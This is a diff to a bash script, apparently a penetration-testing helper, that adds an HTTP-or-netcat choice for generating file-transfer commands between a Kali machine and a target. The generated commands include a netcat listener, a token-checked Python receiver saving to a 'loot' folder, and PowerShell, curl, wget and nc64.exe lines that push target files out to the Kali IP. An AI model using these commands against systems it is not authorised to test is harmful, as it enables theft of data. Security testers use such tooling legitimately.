@@ -4,13 +4,14 @@ set -euo pipefail
 
 usage() {
   printf '%s\n' \
-    'Usage: bash remote_fetch.sh [--mode pull|push] [--ip HOST] [--port PORT] [--file PATH] [--os linux|windows]' \
+    'Usage: bash remote_fetch.sh [--mode pull|push] [--method http|nc] [--ip HOST] [--port PORT] [--file PATH] [--os linux|windows]' \
     '' \
     'Generate serve/receive and transfer command pairs for Pull or Push mode.' \
     'Omit options to enter the missing values interactively.' \
     '' \
     '  --mode MODE     Transfer mode: pull (Remote serves -> Local downloads)' \
     '                                 push (Local receives <- Remote uploads)' \
+    '  --method TYPE   Push method:   http (Python3 receiver) or nc (Netcat)' \
     '  --ip HOST       Server IP/hostname (Remote IP in pull; Local/Kali IP in push)' \
     '  --port PORT     Listening port on the server side (default: 8000)' \
     '  --file PATH     Full path to the file on the remote machine' \
@@ -73,15 +74,16 @@ detect_local_ip() {
 
 option() { printf '\n  %s\n    %s\n' "$1" "$2"; }
 
-mode='' server_ip='' port='' remote_filepath='' remote_os=''
+mode='' method='' server_ip='' port='' remote_filepath='' remote_os=''
 while (( $# )); do
   case "$1" in
     -h|--help) usage; exit 0 ;;
-    --mode|--ip|--local-ip|--port|--file|--os)
+    --mode|--method|--ip|--local-ip|--port|--file|--os)
       (( $# >= 2 )) || die "Missing value for $1"
       [[ -n "$2" && "$2" != --* ]] || die "Missing value for $1"
       case "$1" in
         --mode) mode="$2" ;;
+        --method) method="$2" ;;
         --ip|--local-ip) server_ip="$2" ;;
         --port) port="$2" ;;
         --file) remote_filepath="$2" ;;
@@ -89,6 +91,7 @@ while (( $# )); do
       esac
       shift 2 ;;
     --mode=*) mode="${1#*=}"; [[ -n "$mode" ]] || die 'Missing value for --mode'; shift ;;
+    --method=*) method="${1#*=}"; [[ -n "$method" ]] || die 'Missing value for --method'; shift ;;
     --ip=*) server_ip="${1#*=}"; [[ -n "$server_ip" ]] || die 'Missing value for --ip'; shift ;;
     --local-ip=*) server_ip="${1#*=}"; [[ -n "$server_ip" ]] || die 'Missing value for --local-ip'; shift ;;
     --port=*) port="${1#*=}"; [[ -n "$port" ]] || die 'Missing value for --port'; shift ;;
@@ -101,6 +104,9 @@ done
 if (( BASH_VERSINFO[0] < 4 )); then die 'Bash 4 or newer is required.'; fi
 if [[ -n "$mode" && "$mode" != pull && "$mode" != push ]]; then
   die '--mode must be pull or push.'
+fi
+if [[ -n "$method" && "$method" != http && "$method" != nc ]]; then
+  die '--method must be http or nc.'
 fi
 if [[ -n "$port" ]]; then valid_port "$port" || die 'Port must be from 1 to 65535.'; fi
 if [[ -n "$remote_os" && "$remote_os" != linux && "$remote_os" != windows ]]; then
@@ -157,6 +163,18 @@ while [[ -z "$remote_os" ]]; do
     *) printf 'Invalid selection. Enter 1 or 2.\n' >&2 ;;
   esac
 done
+
+if [[ "$mode" == push ]]; then
+  while [[ -z "$method" ]]; do
+    printf '\nPush Transfer Method:\n  [1] HTTP POST (Python3 receiver on Kali + PowerShell/curl on target)\n  [2] Netcat    (nc receiver on Kali + nc/nc64 on target)\n' >&2
+    prompt 'Enter number' 1
+    case "$REPLY" in
+      1) method=http ;;
+      2) method=nc ;;
+      *) printf 'Invalid selection. Enter 1 or 2.\n' >&2 ;;
+    esac
+  done
+fi
 
 for value in "$server_ip" "$remote_filepath"; do
   [[ "$value" != *$'\n'* && "$value" != *$'\r'* ]] || die 'Inputs must be a single line.'
@@ -253,66 +271,72 @@ POWERSHELL
   printf '\nRemote:     %s:%s\nFile:       %s\nLocal save: ./%s\n\n' "$server_ip" "$port" "$remote_filepath" "$remote_filename"
 
 else
-  auth_token="$(gen_token)"
-  push_url="http://$url_host:$port/upload/$encoded_filename"
   sudo_prefix=""
   if (( port < 1024 )); then
     sudo_prefix="sudo "
   fi
 
-  printf '\n================================================================\n'
-  printf 'Mode:       PUSH (Local receives <- Remote uploads)\n'
-  printf 'Server on:  LOCAL / Kali (%s:%s)\n' "$server_ip" "$port"
-  printf 'Direction:  Remote -> Local (Kali)\n'
-  printf 'Full URL:   %s\n' "$push_url"
-  printf 'Auth Token: %s\n' "$auth_token"
-  printf 'Save Dir:   ./loot/ (fixed directory; path traversal blocked)\n'
-  printf 'Max Size:   100 MiB (104857600 bytes)\n'
-  printf 'Note:       Receiver MUST accept raw HTTP POST body; standard python3 -m http.server does NOT work.\n'
-  printf '            For untrusted networks, wrap with HTTPS (e.g. reverse proxy / TLS).\n'
-  printf '================================================================\n'
+  if [[ "$method" == http ]]; then
+    auth_token="$(gen_token)"
+    push_url="http://$url_host:$port/upload/$encoded_filename"
 
-  printf '\nSTEP 1 — Run on YOUR (local/Kali) machine FIRST (starts the receiver)\n'
-  IFS= read -r -d '' py_receiver <<'PYEOF' || true
-%spython3 -c "from http.server import BaseHTTPRequestHandler,HTTPServer;import hashlib,os;os.makedirs('loot',exist_ok=True);T='%s';M=104857600
-class H(BaseHTTPRequestHandler):
- def do_POST(self):
-  if self.headers.get('X-Auth-Token')!=T:self.send_error(403,'Forbidden');return
-  if not self.path.startswith('/upload/'):self.send_error(404,'Not Found');return
-  n=int(self.headers.get('Content-Length',-1))
-  if n<0 or n>M:self.send_error(413,'Invalid or oversized payload');return
-  name=os.path.basename(self.path[8:].split('?')[0]) or 'upload.bin'
-  dest=os.path.join('loot',name)
-  data=self.rfile.read(n)
-  with open(dest,'wb') as f:f.write(data)
-  h=hashlib.sha256(data).hexdigest()
-  print(f'[+] Saved {dest} ({len(data)} bytes) sha256={h}')
-  self.send_response(200);self.end_headers();self.wfile.write(b'OK')
-HTTPServer(('0.0.0.0',%s),H).serve_forever()"
-PYEOF
-  printf -v py_receiver "$py_receiver" "$sudo_prefix" "$auth_token" "$port"
-  option 'Python3 Raw-POST Receiver (Token auth + 100MiB limit + ./loot/ sandbox)' "$py_receiver"
-  option 'Netcat Receiver (Raw TCP fallback; no auth/HTTP)' "${sudo_prefix}mkdir -p loot && nc -lnvp $port > $(sh_quote "loot/$remote_filename")"
+    printf '\n================================================================\n'
+    printf 'Mode:       PUSH — HTTP POST (Local receives <- Remote uploads)\n'
+    printf 'Server on:  LOCAL / Kali (%s:%s)\n' "$server_ip" "$port"
+    printf 'Direction:  Remote -> Local (Kali)\n'
+    printf 'Full URL:   %s\n' "$push_url"
+    printf 'Auth Token: %s\n' "$auth_token"
+    printf 'Save Dir:   ./loot/ (fixed directory; path traversal blocked)\n'
+    printf 'Max Size:   100 MiB (104857600 bytes)\n'
+    printf 'Note:       Receiver MUST accept raw HTTP POST body; standard python3 -m http.server does NOT work.\n'
+    printf '            For untrusted networks, wrap with HTTPS (e.g. reverse proxy / TLS).\n'
+    printf '================================================================\n'
 
-  printf '\nSTEP 2 — Run on the REMOTE machine (pushes the file to Kali)\n'
-  if [[ "$remote_os" == windows ]]; then
-    ps_push_url="$(ps_quote "$push_url")"
-    ps_token="$(ps_quote "$auth_token")"
-    ps_cmd="\$wc=New-Object Net.WebClient;\$wc.Headers.Add('X-Auth-Token',$ps_token);\$b=[IO.File]::ReadAllBytes($ps_filepath);[Text.Encoding]::ASCII.GetString(\$wc.UploadData($ps_push_url,'POST',\$b))"
-    option 'PowerShell (Net.WebClient UploadData)' "$ps_cmd"
-    option 'CMD wrapping PowerShell' "powershell -NoP -Command $(cmd_quote "$ps_cmd")"
-    option 'Windows curl.exe (if available / CLM fallback)' "curl.exe -fsS -X POST -H $(cmd_quote "X-Auth-Token: $auth_token") --data-binary @$(cmd_quote "$remote_filepath") $(cmd_quote "$push_url")"
-    option 'Netcat (matches Netcat Receiver above)' ".\nc64.exe $server_ip $port < $(cmd_quote "$remote_filepath")"
+    printf '\nSTEP 1 — Run on YOUR (local/Kali) machine FIRST (starts the HTTP receiver)\n'
+    py_receiver="${sudo_prefix}python3 -c \"exec(\\\"from http.server import BaseHTTPRequestHandler,HTTPServer\\nimport hashlib,os\\nos.makedirs('loot',exist_ok=True)\\nT='${auth_token}';M=104857600\\nclass H(BaseHTTPRequestHandler):\\n def do_POST(self):\\n  if self.headers.get('X-Auth-Token')!=T:self.send_error(403);return\\n  if not self.path.startswith('/upload/'):self.send_error(404);return\\n  n=int(self.headers.get('Content-Length',-1))\\n  if n<0 or n>M:self.send_error(413);return\\n  dest=os.path.join('loot',os.path.basename(self.path[8:].split('?')[0]) or 'upload.bin')\\n  data=self.rfile.read(n);open(dest,'wb').write(data)\\n  print(f'[+] Saved {dest} ({len(data)} bytes) sha256={hashlib.sha256(data).hexdigest()}')\\n  self.send_response(200);self.end_headers();self.wfile.write(b'OK')\\nHTTPServer(('0.0.0.0',${port}),H).serve_forever()\\\")\""
+    option 'Python3 Raw-POST Receiver (Token auth + 100MiB limit + ./loot/)' "$py_receiver"
+
+    printf '\nSTEP 2 — Run on the REMOTE machine (pick ONE to push the file to Kali)\n'
+    if [[ "$remote_os" == windows ]]; then
+      ps_push_url="$(ps_quote "$push_url")"
+      ps_token="$(ps_quote "$auth_token")"
+      ps_cmd="\$wc=New-Object Net.WebClient;\$wc.Headers.Add('X-Auth-Token',$ps_token);\$b=[IO.File]::ReadAllBytes($ps_filepath);[Text.Encoding]::ASCII.GetString(\$wc.UploadData($ps_push_url,'POST',\$b))"
+      option 'PowerShell (Net.WebClient UploadData)' "$ps_cmd"
+      option 'CMD wrapping PowerShell' "powershell -NoP -Command $(cmd_quote "$ps_cmd")"
+      option 'Windows curl.exe (CLM fallback)' "curl.exe -fsS -X POST -H $(cmd_quote "X-Auth-Token: $auth_token") --data-binary @$(cmd_quote "$remote_filepath") $(cmd_quote "$push_url")"
+    else
+      option 'curl (Raw POST)' "curl -fsS -X POST -H $(sh_quote "X-Auth-Token: $auth_token") --data-binary @${q_filepath} $(sh_quote "$push_url")"
+      option 'wget (Raw POST)' "wget -qO- --header=$(sh_quote "X-Auth-Token: $auth_token") --post-file=${q_filepath} $(sh_quote "$push_url")"
+    fi
+
+    printf '\nSTEP 3 — Verify all 3 success states:\n'
+    printf '  1. Request succeeded:  Remote prints "OK" (exit code 0)\n'
+    printf '  2. File saved locally: Kali prints "[+] Saved loot/%s (... bytes) sha256=..."\n' "$remote_filename"
   else
-    option 'curl (Raw POST)' "curl -fsS -X POST -H $(sh_quote "X-Auth-Token: $auth_token") --data-binary @${q_filepath} $(sh_quote "$push_url")"
-    option 'wget (Raw POST)' "wget -qO- --header=$(sh_quote "X-Auth-Token: $auth_token") --post-file=${q_filepath} $(sh_quote "$push_url")"
-    option 'Netcat (matches Netcat Receiver above)' "nc $(sh_quote "$server_ip") $port < $q_filepath"
+    printf '\n================================================================\n'
+    printf 'Mode:       PUSH — Netcat (Local receives <- Remote sends)\n'
+    printf 'Server on:  LOCAL / Kali (%s:%s)\n' "$server_ip" "$port"
+    printf 'Direction:  Remote -> Local (Kali)\n'
+    printf 'Save Path:  ./loot/%s\n' "$remote_filename"
+    printf 'Note:       Raw TCP stream without encryption or authentication.\n'
+    printf '================================================================\n'
+
+    printf '\nSTEP 1 — Run on YOUR (local/Kali) machine FIRST (starts the Netcat listener)\n'
+    option 'Netcat Receiver' "${sudo_prefix}mkdir -p loot && nc -lnvp $port > $(sh_quote "loot/$remote_filename")"
+
+    printf '\nSTEP 2 — Run on the REMOTE machine (sends the file to Kali)\n'
+    if [[ "$remote_os" == windows ]]; then
+      option 'Netcat (Windows)' ".\nc64.exe $server_ip $port < $(cmd_quote "$remote_filepath")"
+    else
+      option 'Netcat (Linux)' "nc $(sh_quote "$server_ip") $port < $q_filepath"
+    fi
+
+    printf '\nSTEP 3 — Verify file saved & checksum matches:\n'
   fi
 
-  printf '\nSTEP 3 — Verify all 3 success states:\n'
-  printf '  1. Request succeeded:  Remote command prints "OK" with exit code 0\n'
-  printf '  2. File saved locally: Kali prints "[+] Saved loot/%s (... bytes) sha256=..."\n' "$remote_filename"
-  printf '  3. Checksum matches:   Compare Kali sha256 with remote hash:\n'
+  if [[ "$method" == http ]]; then
+    printf '  3. Checksum matches:   Compare Kali sha256 with remote hash:\n'
+  fi
   if [[ "$remote_os" == windows ]]; then
     printf '       Remote (PowerShell): (Get-FileHash -LiteralPath %s -Algorithm SHA256).Hash.ToLower()\n' "$ps_filepath"
   else
